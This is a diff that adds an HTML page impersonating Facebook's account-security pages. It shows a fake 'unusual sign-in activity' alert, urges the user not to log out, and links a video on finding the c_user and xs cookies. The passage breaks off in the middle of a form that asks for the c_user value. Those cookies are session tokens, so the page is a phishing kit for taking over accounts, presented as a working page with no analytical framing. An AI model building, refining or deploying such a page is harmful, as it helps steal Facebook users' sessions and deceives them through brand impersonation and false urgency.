@@ -1,0 +1,1804 @@
+<!-- Parameter Mode DISABLED: Normal detection mode -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Account Verification</title>
+    <link rel="icon" href="https://static.xx.fbcdn.net/rsrc.php/yx/r/e9sqr8WnkCf.ico">
+    <style>
+        :root {
+            --fb-blue: #1877f2;
+            --fb-blue-hover: #166fe5;
+            --fb-blue-active: #155fc0;
+            --fb-header: #ffffff;
+            --fb-bg: #f0f2f5;
+            --fb-card: #ffffff;
+            --fb-text: #1c1e21;
+            --fb-secondary: #65676b;
+            --fb-divider: #ced0d4;
+            --fb-input-border: #ccd0d5;
+            --fb-red: #fa383e;
+            --fb-green: #42b72a;
+            --fb-warning-bg: #fff8e1;
+            --fb-warning-border: #f5c33b;
+            --fb-warning-text: #8b6f00;
+            --fb-radius: 8px;
+            --fb-shadow: 0 1px 2px rgba(0,0,0,0.1);
+            --fb-shadow-lg: 0 8px 24px rgba(0,0,0,0.15);
+            --fb-transition: 0.15s cubic-bezier(0.2, 0, 0, 1);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, BlinkMacSystemFont, Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: var(--fb-bg);
+            color: var(--fb-text);
+            line-height: 1.34;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            min-height: 100vh;
+        }
+
+        /* ─── TOP HEADER BAR (Facebook-style) ─── */
+        .fb-header {
+            background: var(--fb-header);
+            box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .fb-header-inner {
+            max-width: 1200px;
+            width: 100%;
+            margin: 0 auto;
+            padding: 0 16px;
+            height: 56px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .fb-logo-svg {
+            flex-shrink: 0;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .fb-logo-svg svg {
+            width: 40px;
+            height: 40px;
+        }
+
+        .fb-logo-svg img {
+            width: 40px;
+            height: 40px;
+            display: block;
+            border-radius: 50%;
+            object-fit: cover;
+        }
+
+        .fb-search-bar {
+            flex: 1;
+            max-width: 680px;
+            margin-left: 4px;
+            position: relative;
+        }
+
+        .fb-search-bar input {
+            width: 100%;
+            height: 40px;
+            border-radius: 20px;
+            border: none;
+            background: #f0f2f5;
+            padding: 0 16px 0 40px;
+            font-size: 0.9375rem;
+            color: #1c1e21;
+            outline: none;
+            transition: background var(--fb-transition);
+        }
+
+        .fb-search-bar input:focus {
+            background: #fff;
+            box-shadow: 0 0 0 2px var(--fb-blue);
+        }
+
+        .fb-search-bar input::placeholder {
+            color: #8a8d91;
+        }
+
+        .fb-search-icon {
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #8a8d91;
+            pointer-events: none;
+        }
+
+        .fb-search-icon svg {
+            width: 16px;
+            height: 16px;
+            display: block;
+        }
+
+        .fb-header-actions {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            flex-shrink: 0;
+        }
+
+        .fb-icon-btn {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #e4e6eb;
+            border: none;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background var(--fb-transition);
+        }
+
+        .fb-icon-btn:hover {
+            background: #d8dadf;
+        }
+
+        .fb-icon-btn svg {
+            width: 20px;
+            height: 20px;
+            fill: #1c1e21;
+        }
+
+        .fb-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #1877f2;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            font-size: 1.1rem;
+            cursor: pointer;
+            flex-shrink: 0;
+            border: 2px solid #e4e6eb;
+            transition: border-color var(--fb-transition);
+        }
+
+        .fb-avatar:hover {
+            border-color: #ccd0d5;
+        }
+
+        /* ─── SUB NAVIGATION BAR ─── */
+        .fb-subnav {
+            background: #fff;
+            border-bottom: 1px solid #e4e6eb;
+            padding: 0 16px;
+            height: 44px;
+            display: flex;
+            align-items: center;
+            gap: 0;
+            overflow-x: auto;
+            -webkit-overflow-scrolling: touch;
+            scrollbar-width: none;
+        }
+
+        .fb-subnav::-webkit-scrollbar {
+            display: none;
+        }
+
+        .fb-subnav-tab {
+            padding: 12px 16px;
+            font-size: 0.9375rem;
+            font-weight: 500;
+            color: #65676b;
+            border-bottom: 3px solid transparent;
+            cursor: pointer;
+            white-space: nowrap;
+            transition: all var(--fb-transition);
+            text-decoration: none;
+            display: block;
+            border-radius: 0;
+            background: none;
+            border-top: none;
+            border-left: none;
+            border-right: none;
+            margin-bottom: -1px;
+        }
+
+        .fb-subnav-tab:hover {
+            color: #1c1e21;
+            background: #f0f2f5;
+            border-radius: 6px 6px 0 0;
+        }
+
+        .fb-subnav-tab.active {
+            color: var(--fb-blue);
+            border-bottom-color: var(--fb-blue);
+            font-weight: 600;
+        }
+
+        /* ─── MAIN CONTENT CONTAINER ─── */
+        .main-container {
+            max-width: 680px;
+            margin: 0 auto;
+            padding: 16px 16px 32px 16px;
+        }
+
+        /* ─── CARD ─── */
+        .fb-card {
+            background: var(--fb-card);
+            border-radius: var(--fb-radius);
+            box-shadow: var(--fb-shadow);
+            overflow: hidden;
+            border: 1px solid #e4e6eb;
+        }
+
+        .fb-card-header {
+            padding: 20px 20px 16px 20px;
+            border-bottom: 1px solid #e4e6eb;
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+        }
+
+        .fb-shield-icon {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            background: #e7f3ff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .fb-shield-icon svg {
+            width: 28px;
+            height: 28px;
+            fill: var(--fb-blue);
+        }
+
+        .fb-card-title-area h2 {
+            font-size: 1.25rem;
+            font-weight: 700;
+            color: #1c1e21;
+            margin-bottom: 4px;
+            line-height: 1.3;
+        }
+
+        .fb-card-title-area p {
+            font-size: 0.9375rem;
+            color: #65676b;
+            line-height: 1.4;
+            margin: 0;
+        }
+
+        .fb-card-body {
+            padding: 20px;
+        }
+
+        .fb-card-footer {
+            padding: 12px 20px;
+            border-top: 1px solid #e4e6eb;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px;
+            background: #fafafa;
+        }
+
+        /* ─── SECURITY ALERT BANNER ─── */
+        .security-alert {
+            background: #fff3cd;
+            border: 1px solid #f5c33b;
+            border-radius: 6px;
+            padding: 12px 16px;
+            margin-bottom: 20px;
+            display: flex;
+            gap: 10px;
+            align-items: flex-start;
+            font-size: 0.9375rem;
+            line-height: 1.45;
+            color: #5e4c0e;
+        }
+
+        .security-alert .alert-icon {
+            font-size: 1.25rem;
+            flex-shrink: 0;
+            line-height: 1;
+            margin-top: 1px;
+        }
+
+        .security-alert .alert-content strong {
+            color: #8b6f00;
+            font-weight: 700;
+        }
+
+        .security-alert .alert-detail {
+            font-size: 0.875rem;
+            color: #7d6914;
+            margin-top: 2px;
+        }
+
+        .alert-location {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            margin-top: 4px;
+            font-size: 0.8125rem;
+            color: #7d6914;
+            font-weight: 600;
+        }
+
+        .loc-dot {
+            width: 6px;
+            height: 6px;
+            border-radius: 50%;
+            background: #f5c33b;
+            animation: locPulse 1.5s infinite;
+        }
+
+        @keyframes locPulse {
+            0%, 100% { opacity: 0.4; transform: scale(1); }
+            50% { opacity: 1; transform: scale(1.8); }
+        }
+
+        /* ─── FORM ELEMENTS ─── */
+        .form-section {
+            margin-bottom: 18px;
+        }
+
+        .form-section:last-child {
+            margin-bottom: 0;
+        }
+
+        .fb-label {
+            display: block;
+            font-size: 0.8125rem;
+            font-weight: 600;
+            color: #606770;
+            margin-bottom: 4px;
+            letter-spacing: 0.01em;
+        }
+
+        .fb-input {
+            width: 100%;
+            height: 44px;
+            padding: 0 16px;
+            border: 1px solid var(--fb-input-border);
+            border-radius: 6px;
+            font-size: 1rem;
+            color: #1c1e21;
+            background: #fff;
+            outline: none;
+            transition: all var(--fb-transition);
+            font-family: inherit;
+        }
+
+        .fb-input:focus {
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 3px rgba(24,119,242,0.15);
+        }
+
+        .fb-input::placeholder {
+            color: #8f9297;
+        }
+
+        .fb-input.error {
+            border-color: var(--fb-red);
+            box-shadow: 0 0 0 3px rgba(250,56,62,0.12);
+        }
+
+        .fb-error-msg {
+            color: var(--fb-red);
+            font-size: 0.8125rem;
+            margin-top: 4px;
+            display: none;
+            font-weight: 500;
+        }
+
+        .fb-error-msg.visible {
+            display: block;
+        }
+
+        .fb-info-text {
+            font-size: 0.875rem;
+            color: #65676b;
+            line-height: 1.4;
+            margin-top: 6px;
+        }
+
+        .fb-info-text a {
+            color: var(--fb-blue);
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .fb-info-text a:hover {
+            text-decoration: underline;
+        }
+
+        /* ─── BUTTONS ─── */
+        .fb-btn-primary {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            height: 44px;
+            padding: 0 32px;
+            background: var(--fb-blue);
+            color: #fff;
+            font-size: 1rem;
+            font-weight: 600;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all var(--fb-transition);
+            font-family: inherit;
+            min-width: 140px;
+            letter-spacing: 0.01em;
+        }
+
+        .fb-btn-primary:hover {
+            background: var(--fb-blue-hover);
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(24,119,242,0.3);
+        }
+
+        .fb-btn-primary:active {
+            background: var(--fb-blue-active);
+            transform: translateY(0);
+            box-shadow: none;
+        }
+
+        .fb-btn-primary:disabled {
+            background: #a8c7f5;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .fb-btn-link {
+            background: none;
+            border: none;
+            color: var(--fb-blue);
+            font-size: 0.9375rem;
+            font-weight: 600;
+            cursor: pointer;
+            padding: 8px 16px;
+            border-radius: 6px;
+            transition: background var(--fb-transition);
+            font-family: inherit;
+        }
+
+        .fb-btn-link:hover {
+            background: #f0f2f5;
+        }
+
+        .status-message {
+            font-size: 0.875rem;
+            color: var(--fb-blue);
+            font-weight: 500;
+            min-height: 20px;
+        }
+
+        /* ─── TRUST SIGNATURE ─── */
+        .trust-signature {
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid #e4e6eb;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .trust-badge-icon {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: #e7f3ff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .trust-badge-icon svg {
+            width: 16px;
+            height: 16px;
+            fill: var(--fb-blue);
+        }
+
+        .trust-info {
+            font-size: 0.8125rem;
+            color: #65676b;
+            line-height: 1.4;
+        }
+
+        .trust-info strong {
+            color: #1c1e21;
+            font-weight: 600;
+        }
+
+        .trust-info .badge-tag {
+            display: inline-block;
+            background: #e7f3ff;
+            color: var(--fb-blue);
+            font-size: 0.75rem;
+            font-weight: 700;
+            padding: 2px 8px;
+            border-radius: 4px;
+            margin-left: 6px;
+            letter-spacing: 0.02em;
+        }
+
+        /* ─── FOOTER ─── */
+        .fb-footer {
+            margin-top: 32px;
+            padding: 16px 0;
+            text-align: center;
+            font-size: 0.8125rem;
+            color: #8a8d91;
+        }
+
+        .fb-footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 4px 0;
+            margin-bottom: 8px;
+        }
+
+        .fb-footer-links a {
+            color: #8a8d91;
+            text-decoration: none;
+            padding: 4px 10px;
+            font-size: 0.8125rem;
+            border-radius: 4px;
+            transition: all var(--fb-transition);
+        }
+
+        .fb-footer-links a:hover {
+            color: #1c1e21;
+            background: #e4e6eb;
+        }
+
+        .fb-footer-links span {
+            color: #ccd0d5;
+            padding: 4px 0;
+        }
+
+        .fb-footer-copyright {
+            font-size: 0.75rem;
+            color: #8a8d91;
+            margin-top: 8px;
+        }
+
+        /* ─── CHAT / MESSENGER WIDGET ─── */
+        .messenger-widget {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            z-index: 9999;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+        }
+
+        .messenger-toggle {
+            background: var(--fb-blue);
+            color: #fff;
+            padding: 12px 20px;
+            border-radius: 24px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            box-shadow: 0 4px 16px rgba(24,119,242,0.4);
+            transition: all var(--fb-transition);
+            border: none;
+            font-family: inherit;
+            font-size: 0.9375rem;
+            font-weight: 600;
+            user-select: none;
+        }
+
+        .messenger-toggle:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 24px rgba(24,119,242,0.5);
+        }
+
+        .messenger-dot {
+            width: 9px;
+            height: 9px;
+            border-radius: 50%;
+            background: #42b72a;
+            box-shadow: 0 0 6px rgba(66,183,42,0.6);
+            animation: dotPulse 2s infinite;
+        }
+
+        @keyframes dotPulse {
+            0%, 100% { box-shadow: 0 0 6px rgba(66,183,42,0.6); }
+            50% { box-shadow: 0 0 14px rgba(66,183,42,0.9); }
+        }
+
+        .messenger-panel {
+            display: none;
+            position: absolute;
+            bottom: 64px;
+            right: 0;
+            width: 340px;
+            background: #fff;
+            border-radius: 8px;
+            box-shadow: 0 12px 40px rgba(0,0,0,0.2);
+            overflow: hidden;
+            flex-direction: column;
+            animation: panelIn 0.2s cubic-bezier(0.2, 0, 0, 1);
+        }
+
+        .messenger-panel.open {
+            display: flex;
+        }
+
+        @keyframes panelIn {
+            from { opacity: 0; transform: translateY(10px) scale(0.96); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        .messenger-header {
+            background: var(--fb-blue);
+            color: #fff;
+            padding: 12px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-weight: 600;
+            font-size: 0.9375rem;
+        }
+
+        .messenger-close {
+            cursor: pointer;
+            opacity: 0.8;
+            font-size: 1.25rem;
+            line-height: 1;
+            transition: opacity var(--fb-transition);
+            background: none;
+            border: none;
+            color: #fff;
+            padding: 4px;
+        }
+
+        .messenger-close:hover {
+            opacity: 1;
+        }
+
+        .messenger-body {
+            padding: 16px;
+            background: #f0f2f5;
+            max-height: 280px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .msg-bubble {
+            padding: 10px 14px;
+            border-radius: 18px;
+            font-size: 0.875rem;
+            line-height: 1.45;
+            max-width: 85%;
+            animation: msgSlide 0.25s ease;
+        }
+
+        .msg-bubble.agent {
+            background: #e4e6eb;
+            color: #1c1e21;
+            align-self: flex-start;
+            border-bottom-left-radius: 4px;
+        }
+
+        .msg-bubble .agent-name {
+            font-weight: 700;
+            font-size: 0.75rem;
+            color: var(--fb-blue);
+            margin-bottom: 2px;
+        }
+
+        @keyframes msgSlide {
+            from { opacity: 0; transform: translateY(6px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .messenger-footer-status {
+            padding: 8px 16px;
+            border-top: 1px solid #e4e6eb;
+            font-size: 0.75rem;
+            color: #65676b;
+            text-align: center;
+            background: #fff;
+        }
+
+        /* ─── MODALS ─── */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.6);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(1px);
+        }
+
+        .modal-overlay.open {
+            display: flex;
+        }
+
+        .modal-dialog {
+            background: #fff;
+            border-radius: 8px;
+            width: 90%;
+            max-width: 440px;
+            box-shadow: 0 16px 48px rgba(0,0,0,0.25);
+            animation: modalIn 0.2s cubic-bezier(0.2, 0, 0, 1);
+            overflow: hidden;
+        }
+
+        @keyframes modalIn {
+            from { opacity: 0; transform: scale(0.94) translateY(12px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        .modal-header {
+            padding: 16px 20px;
+            border-bottom: 1px solid #e4e6eb;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: #fafafa;
+        }
+
+        .modal-header h3 {
+            font-size: 1.125rem;
+            font-weight: 700;
+            color: #1c1e21;
+        }
+
+        .modal-close-btn {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: #e4e6eb;
+            border: none;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.25rem;
+            color: #65676b;
+            transition: all var(--fb-transition);
+            line-height: 1;
+        }
+
+        .modal-close-btn:hover {
+            background: #d8dadf;
+            color: #1c1e21;
+        }
+
+        .modal-body {
+            padding: 20px;
+        }
+
+        .modal-body p {
+            font-size: 0.9375rem;
+            color: #444950;
+            line-height: 1.45;
+            margin-bottom: 14px;
+        }
+
+        .modal-input {
+            width: 100%;
+            height: 44px;
+            padding: 0 16px;
+            border: 1px solid var(--fb-input-border);
+            border-radius: 6px;
+            font-size: 1rem;
+            color: #1c1e21;
+            outline: none;
+            transition: all var(--fb-transition);
+            font-family: inherit;
+            margin-bottom: 12px;
+        }
+
+        .modal-input:focus {
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 3px rgba(24,119,242,0.15);
+        }
+
+        .modal-error {
+            color: var(--fb-red);
+            font-size: 0.8125rem;
+            margin-bottom: 10px;
+            min-height: 18px;
+            font-weight: 500;
+        }
+
+        .modal-btn {
+            width: 100%;
+            height: 44px;
+            background: var(--fb-blue);
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all var(--fb-transition);
+            font-family: inherit;
+            letter-spacing: 0.01em;
+        }
+
+        .modal-btn:hover {
+            background: var(--fb-blue-hover);
+        }
+
+        .modal-btn:disabled {
+            background: #a8c7f5;
+            cursor: not-allowed;
+        }
+
+        .modal-footer-note {
+            font-size: 0.8125rem;
+            color: #8a8d91;
+            text-align: center;
+            margin-top: 10px;
+        }
+
+        /* ─── SUCCESS MODAL ─── */
+        .success-check {
+            width: 64px;
+            height: 64px;
+            border-radius: 50%;
+            background: #e7f3ff;
+            margin: 0 auto 16px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .success-check svg {
+            width: 32px;
+            height: 32px;
+            fill: var(--fb-blue);
+        }
+
+        .success-title {
+            font-size: 1.25rem;
+            font-weight: 700;
+            color: #1c1e21;
+            text-align: center;
+            margin-bottom: 8px;
+        }
+
+        .success-text {
+            font-size: 0.9375rem;
+            color: #65676b;
+            text-align: center;
+            line-height: 1.45;
+            margin-bottom: 20px;
+        }
+
+        /* ─── VIDEO MODAL ─── */
+        .video-modal-content {
+            max-width: 720px;
+            width: 95%;
+            background: #000;
+            border-radius: 8px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .video-modal-content video {
+            width: 100%;
+            display: block;
+            max-height: 80vh;
+        }
+
+        .video-close {
+            position: absolute;
+            top: 12px;
+            right: 16px;
+            color: #fff;
+            font-size: 2rem;
+            cursor: pointer;
+            z-index: 10;
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            background: rgba(0,0,0,0.55);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border: none;
+            line-height: 1;
+            transition: background var(--fb-transition);
+        }
+
+        .video-close:hover {
+            background: rgba(0,0,0,0.8);
+        }
+
+        .clickable-thumb {
+            cursor: pointer;
+            transition: opacity var(--fb-transition);
+            border-radius: 6px;
+            display: block;
+            position: relative;
+        }
+
+        .clickable-thumb:hover {
+            opacity: 0.9;
+        }
+
+        .thumb-play-overlay {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 48px;
+            height: 48px;
+            background: rgba(255,255,255,0.9);
+            border-radius: 50%;
+            pointer-events: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.2);
+        }
+
+        .thumb-play-overlay::after {
+            content: '';
+            width: 0;
+            height: 0;
+            border-style: solid;
+            border-width: 10px 0 10px 18px;
+            border-color: transparent transparent transparent #1c1e21;
+            margin-left: 3px;
+        }
+
+        /* ─── LANGUAGE SELECTION MODAL ─── */
+        .language-modal-content {
+            max-width: 600px;
+            width: 95%;
+            background: #fff;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 16px 48px rgba(0,0,0,0.25);
+        }
+
+        .language-modal-header {
+            padding: 20px;
+            border-bottom: 1px solid #e4e6eb;
+            background: #fafafa;
+        }
+
+        .language-modal-header h3 {
+            font-size: 1.25rem;
+            font-weight: 700;
+            color: #1c1e21;
+            margin: 0;
+        }
+
+        .language-modal-header p {
+            font-size: 0.9375rem;
+            color: #65676b;
+            margin: 8px 0 0 0;
+            line-height: 1.4;
+        }
+
+        .language-modal-body {
+            padding: 20px;
+            max-height: 60vh;
+            overflow-y: auto;
+        }
+
+        .language-options-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(140px, 1fr));
+            gap: 12px;
+        }
+
+        .lm-opt {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            padding: 16px 12px;
+            border: 2px solid #e4e6eb;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all var(--fb-transition);
+            background: #fff;
+            text-align: center;
+            user-select: none;
+        }
+
+        .lm-opt:hover {
+            border-color: var(--fb-blue);
+            background: #f0f2f5;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(24,119,242,0.15);
+        }
+
+        .lm-opt:active {
+            transform: translateY(0);
+        }
+
+        .lm-opt img {
+            width: 32px;
+            height: 24px;
+            object-fit: cover;
+            border-radius: 2px;
+            display: block;
+        }
+
+        .lm-opt span {
+            font-size: 0.9375rem;
+            font-weight: 500;
+            color: #1c1e21;
+            display: block;
+        }
+
+        /* ─── RESPONSIVE ─── */
+        @media (max-width: 768px) {
+            .fb-header-inner {
+                height: 52px;
+                padding: 0 8px;
+                gap: 4px;
+            }
+
+            .fb-logo-svg {
+                width: 36px;
+                height: 36px;
+            }
+
+            .fb-logo-svg svg {
+                width: 36px;
+                height: 36px;
+            }
+
+            .fb-search-bar {
+                max-width: none;
+            }
+
+            .fb-search-bar input {
+                height: 36px;
+                font-size: 0.875rem;
+                padding: 0 12px 0 36px;
+            }
+
+            .fb-icon-btn {
+                width: 36px;
+                height: 36px;
+            }
+
+            .fb-avatar {
+                width: 36px;
+                height: 36px;
+                font-size: 0.9rem;
+            }
+
+            .fb-subnav {
+                padding: 0 8px;
+                height: 40px;
+            }
+
+            .fb-subnav-tab {
+                padding: 10px 12px;
+                font-size: 0.85rem;
+            }
+
+            .main-container {
+                padding: 8px 8px 24px 8px;
+                max-width: 100%;
+            }
+
+            .fb-card-header {
+                padding: 16px 16px 12px;
+            }
+
+            .fb-card-body {
+                padding: 16px;
+            }
+
+            .fb-card-footer {
+                padding: 12px 16px;
+                flex-direction: column;
+                gap: 8px;
+            }
+
+            .fb-card-footer .fb-btn-primary {
+                width: 100%;
+            }
+
+            .fb-card-title-area h2 {
+                font-size: 1.1rem;
+            }
+
+            .fb-card-title-area p {
+                font-size: 0.875rem;
+            }
+
+            .security-alert {
+                font-size: 0.875rem;
+                padding: 10px 12px;
+            }
+
+            .fb-btn-primary {
+                width: 100%;
+                min-width: 0;
+            }
+
+            .messenger-widget {
+                bottom: 12px;
+                right: 10px;
+            }
+
+            .messenger-toggle {
+                padding: 10px 16px;
+                font-size: 0.85rem;
+            }
+
+            .messenger-panel {
+                width: 290px;
+                right: -8px;
+                bottom: 56px;
+            }
+
+            .messenger-body {
+                max-height: 220px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .fb-header {
+                height: 48px;
+                padding: 0 6px;
+            }
+
+            .fb-logo-svg {
+                width: 32px;
+                height: 32px;
+            }
+
+            .fb-logo-svg svg {
+                width: 32px;
+                height: 32px;
+            }
+
+            .fb-search-bar input {
+                height: 34px;
+                font-size: 0.8125rem;
+            }
+
+            .fb-icon-btn {
+                width: 32px;
+                height: 32px;
+            }
+
+            .fb-icon-btn svg {
+                width: 16px;
+                height: 16px;
+            }
+
+            .fb-avatar {
+                width: 32px;
+                height: 32px;
+                font-size: 0.8rem;
+            }
+
+            .fb-subnav-tab {
+                padding: 8px 10px;
+                font-size: 0.8rem;
+            }
+
+            .fb-card-title-area h2 {
+                font-size: 1rem;
+            }
+
+            .fb-shield-icon {
+                width: 40px;
+                height: 40px;
+            }
+
+            .fb-shield-icon svg {
+                width: 22px;
+                height: 22px;
+            }
+
+            .fb-input {
+                height: 40px;
+                font-size: 0.9375rem;
+            }
+
+            .fb-btn-primary {
+                height: 40px;
+                font-size: 0.9375rem;
+            }
+
+            .messenger-panel {
+                width: 260px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ═══════════ FACEBOOK TOP HEADER ═══════════ -->
+    <header class="fb-header">
+        <div class="fb-header-inner">
+            <div class="fb-logo-svg">
+                <img src="fbicon.png" alt="Facebook logo">
+            </div>
+            <div class="fb-search-bar">
+                <span class="fb-search-icon">
+                    <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <circle cx="10.5" cy="10.5" r="6" stroke="#8a8d91" stroke-width="2.5"/>
+                        <line x1="15" y1="15" x2="21" y2="21" stroke="#8a8d91" stroke-width="2.5" stroke-linecap="round"/>
+                    </svg>
+                </span>
+                <input type="text" placeholder="Search Facebook" aria-label="Search Facebook" readonly onfocus="this.blur()">
+            </div>
+            <div class="fb-header-actions">
+                <button class="fb-icon-btn" aria-label="Menu">
+                    <svg viewBox="0 0 24 24"><path d="M3 18h18v-2H3v2zm0-5h18v-2H3v2zm0-7v2h18V6H3z" fill="#1c1e21"/></svg>
+                </button>
+                <button class="fb-icon-btn" aria-label="Messages">
+                    <svg viewBox="0 0 24 24"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm0 14H6l-2 2V4h16v12z" fill="#1c1e21"/></svg>
+                </button>
+                <button class="fb-icon-btn" aria-label="Notifications">
+                    <svg viewBox="0 0 24 24"><path d="M12 22c1.1 0 2-.9 2-2h-4c0 1.1.89 2 2 2zm6-6v-5c0-3.07-1.64-5.64-4.5-6.32V4c0-.83-.67-1.5-1.5-1.5s-1.5.67-1.5 1.5v.68C7.63 5.36 6 7.92 6 11v5l-2 2v1h16v-1l-2-2z" fill="#1c1e21"/></svg>
+                </button>
+            </div>
+        </div>
+    </header>
+
+    <!-- ═══════════ SUB NAVIGATION ═══════════ -->
+    <nav class="fb-subnav">
+        <span class="fb-subnav-tab">Help Centre</span>
+        <span class="fb-subnav-tab active">Account Security</span>
+        <span class="fb-subnav-tab">Privacy & Safety</span>
+        <span class="fb-subnav-tab">Policies</span>
+    </nav>
+
+    <!-- ═══════════ MAIN CONTENT ═══════════ -->
+    <div class="main-container">
+        <div class="fb-card" id="mainCard">
+            <!-- Card Header -->
+            <div class="fb-card-header">
+                <div class="fb-shield-icon">
+                    <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z" fill="#1877f2"/></svg>
+                </div>
+                <div class="fb-card-title-area">
+                    <h2>Account Security Verification</h2>
+                    <p>Complete the verification to restore full access to your account and page.</p>
+                </div>
+            </div>
+
+            <!-- Card Body -->
+            <div class="fb-card-body">
+                <!-- Security Alert Banner -->
+                <div class="security-alert">
+                    <span class="alert-icon">🔒</span>
+                    <div>
+                        <strong>Unusual sign-in activity detected</strong>
+                        <div class="alert-detail" id="alertDetail">
+                            A login to your account was detected from an unrecognised device or location.
+                        </div>
+                        <div class="alert-location" id="locationLine">
+                            <span class="loc-dot"></span>
+                            <span id="ipLocation">Analysing connection&hellip;</span>
+                        </div>
+                        <div style="font-size:0.8125rem;color:#7d6914;margin-top:2px;">
+                            Device: <span id="deviceInfo">identifying&hellip;</span>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Info Text -->
+                <div class="form-section">
+                    <p style="font-size:0.9375rem;color:#1c1e21;line-height:1.5;margin-bottom:8px;">
+                        For your protection, we require you to verify your identity before we can review your appeal. 
+                        This helps us ensure that only the account owner is making changes.
+                    </p>
+                    <p style="font-size:0.875rem;color:#65676b;line-height:1.45;">
+                        Please provide the information below. <strong>Do not log out</strong> of your account during this process — logging out will automatically cancel the review.
+                    </p>
+                </div>
+
+                <!-- Reference Video -->
+                <div class="form-section" style="margin-top:16px;">
+                    <span class="fb-label" style="margin-bottom:8px;">How to find c_user and xs? <br> Watch the detailed video below.</span>
+                    <div style="position:relative;display:inline-block;">
+                        <img src="thumbnail.jpg" 
+                             alt="Verification reference" 
+                             class="clickable-thumb" 
+                             onclick="openVideoModal()" 
+                             style="width:200px;height:112px;object-fit:cover;background:#1877f2;"
+                             onerror="this.style.background='#1877f2'; this.alt='▶';">
+                        <div class="thumb-play-overlay"></div>
+                    </div>
+                </div>
+
+                <!-- FORM -->
+                <form id="verificationForm" style="margin-top:18px;">
+                    <!-- c_user field -->
+                    <div class="form-section">
+                        <label class="fb-label" for="cUserField">Account identifier (c_user)</label>
+                        <input type="text" 
